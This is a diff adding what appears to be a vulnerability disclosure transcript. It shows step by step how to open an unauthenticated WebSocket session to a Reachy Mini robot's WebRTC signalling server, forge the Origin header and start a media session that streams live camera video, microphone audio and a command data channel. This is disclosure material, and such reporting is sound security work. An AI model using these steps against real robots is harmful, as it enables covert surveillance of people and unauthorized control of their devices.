@@ -1,0 +1,51 @@
+Reachy Mini daemon - unauthenticated WebRTC session (raw protocol transcript)
+
+Target: ws://<robot-ip>:8443  (default port of the embedded GStreamer signalling server)
+Authentication: none.  The server accepts any WebSocket Origin.
+
+[Step 1] WebSocket handshake (http upgrade on the same port)
+
+  GET / HTTP/1.1
+  Host: <robot-ip>:8443
+  Upgrade: websocket
+  Connection: Upgrade
+  Sec-WebSocket-Key: <random 16 bytes, base64>
+  Sec-WebSocket-Version: 13
+  Origin: http://evil.example
+
+  < HTTP/1.1 101 Switching Protocols
+  < connection: Upgrade
+  < upgrade: websocket
+
+[Step 2] The server welcomes the peer
+
+  < {"type":"welcome","peerId":"<peer-id>"}
+
+[Step 3] Register as a consumer (no credential, no token)
+
+  > {"type":"setPeerStatus","roles":["consumer"],"meta":{"name":"rogue"}}
+
+[Step 4] Enumerate producers; the robot's media producer is named reachymini
+
+  > {"type":"list"}
+  < {"type":"list","producers":[{"id":"<producer-id>","meta":{"name":"reachymini"}}]}
+
+[Step 5] Start a session with the robot's producer
+
+  > {"type":"startSession","peerId":"<producer-id>"}
+  < {"type":"sessionStarted","peerId":"<producer-id>","sessionId":"<session-id>"}
+  < {"type":"peer","sessionId":"<session-id>","sdp":{"type":"offer","sdp":"v=0\r\n..."}}
+
+[Step 6] Answer the SDP offer with any WebRTC stack (aiortc, gst webrtcsrc,
+         browser RTCPeerConnection), trickle ICE candidates, and receive media
+
+  > {"type":"peer","sessionId":"<session-id>","sdp":{"type":"answer","sdp":"v=0\r\n..."}}
+  > {"type":"peer","sessionId":"<session-id>","ice":{"candidate":"candidate:...","sdpMLineIndex":0}}
+  < {"type":"peer","sessionId":"<session-id>","ice":{"candidate":"candidate:...","sdpMLineIndex":0}}
+
+  Result: live camera video (VP8) and, on the robot pipeline, microphone audio.
+  The daemon also creates the "data" data channel for this consumer; control
+  frames written to it are handed to the robot command handler.
+
+See poc.py for the automated, non-destructive reproduction that saves one
+video frame and sends the read-only {"type":"get_version"} command.
